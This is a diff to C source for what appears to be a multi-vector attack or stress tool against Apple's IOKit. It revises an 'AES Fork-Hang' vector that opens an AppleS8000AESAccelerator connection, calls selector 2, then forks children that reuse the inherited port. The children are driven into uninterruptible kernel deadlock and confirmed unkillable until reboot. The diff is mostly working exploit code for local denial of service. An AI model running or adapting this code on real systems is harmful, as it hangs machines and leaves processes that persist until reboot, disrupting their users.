@@ -196,8 +196,14 @@ static void vector_encoder_iokit(int target_connections) {
 }
 
 /* ---- Vector 4: AES Fork-Hang ---- */
+/*
+ * The hang requires: parent opens AES connection, calls sel 2 (success),
+ * then forks. Child inherits Mach port, calls sel 2 → deadlock.
+ * The child enters uninterruptible kernel wait, becomes unkillable.
+ */
 static void vector_aes_hang(int target_zombies) {
     printf("[AES] Starting: %d fork-hang targets\n", target_zombies);
+    printf("[AES] Step 1: Parent opens AES connection and calls sel 2\n");
 
     io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
         IOServiceMatching("AppleS8000AESAccelerator"));
@@ -206,44 +212,66 @@ static void vector_aes_hang(int target_zombies) {
         return;
     }
 
+    /* Parent opens connection and primes it */
+    io_connect_t conn;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    if (kr != KERN_SUCCESS) {
+        printf("[AES] IOServiceOpen failed: 0x%x\n", kr);
+        IOObjectRelease(svc);
+        return;
+    }
+
+    /* Parent calls sel 2 — this succeeds and primes the AES state */
+    uint64_t sc_out[4] = {0};
+    uint32_t sc_cnt = 4;
+    kr = IOConnectCallMethod(conn, 2, NULL, 0, NULL, 0,
+        sc_out, &sc_cnt, NULL, NULL);
+    printf("[AES] Parent sel 2: 0x%x (should be SUCCESS)\n", kr);
+
+    /* Now fork children — they inherit the Mach port and deadlock */
+    printf("[AES] Step 2: Forking %d children (they will deadlock)\n", target_zombies);
+
     int zombies = 0;
     for (int i = 0; i < target_zombies; i++) {
         pid_t pid = fork();
         if (pid == 0) {
-            /* Child: trigger AES hang */
-            io_connect_t conn;
-            kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
-            if (kr != KERN_SUCCESS) _exit(1);
-
-            uint64_t sc_out[4] = {0};
-            uint32_t sc_cnt = 4;
-            /* sel 2 with scalar output triggers the hang */
+            /* Child: inherited conn, call sel 2 → should deadlock */
+            uint64_t c_out[4] = {0};
+            uint32_t c_cnt = 4;
             IOConnectCallMethod(conn, 2, NULL, 0, NULL, 0,
-                sc_out, &sc_cnt, NULL, NULL);
-
+                c_out, &c_cnt, NULL, NULL);
             /* If we reach here, no hang occurred */
             _exit(0);
         } else if (pid > 0) {
-            /* Parent: wait briefly for child to enter hang */
-            usleep(200000); /* 200ms */
+            /* Parent: wait for child to enter hang state */
+            usleep(500000); /* 500ms — give child time to enter kernel */
 
             int status;
             pid_t result = waitpid(pid, &status, WNOHANG);
             if (result == 0) {
-                /* Child still running (hung) */
+                /* Child still running (hung in kernel) */
                 zombies++;
-                printf("[AES] Child %d appears hung (zombie #%d)\n", pid, zombies);
-                /* Send SIGKILL — it will become unkillable */
+                printf("[AES] Child %d appears HUNG (zombie #%d)\n", pid, zombies);
+                /* SIGKILL will NOT work — it's in uninterruptible state */
                 kill(pid, SIGKILL);
+                usleep(100000);
+                /* Verify it's still alive */
+                result = waitpid(pid, &status, WNOHANG);
+                if (result == 0)
+                    printf("[AES] Child %d confirmed UNKILLABLE\n", pid);
             } else {
-                printf("[AES] Child %d exited normally\n", pid);
+                printf("[AES] Child %d exited (status=%d)\n", pid,
+                    WIFEXITED(status) ? WEXITSTATUS(status) : -1);
             }
         }
     }
 
     g_metrics.aes_zombies = zombies;
+    /* Don't close conn — children might still reference it */
     IOObjectRelease(svc);
-    printf("[AES] Done: %d zombie/hung processes\n", zombies);
+    printf("[AES] Done: %d zombie/unkillable processes created\n", zombies);
+    if (zombies > 0)
+        printf("[AES] WARNING: Zombie processes persist until reboot!\n");
 }
 
 /* ---- System Stability Check ---- */
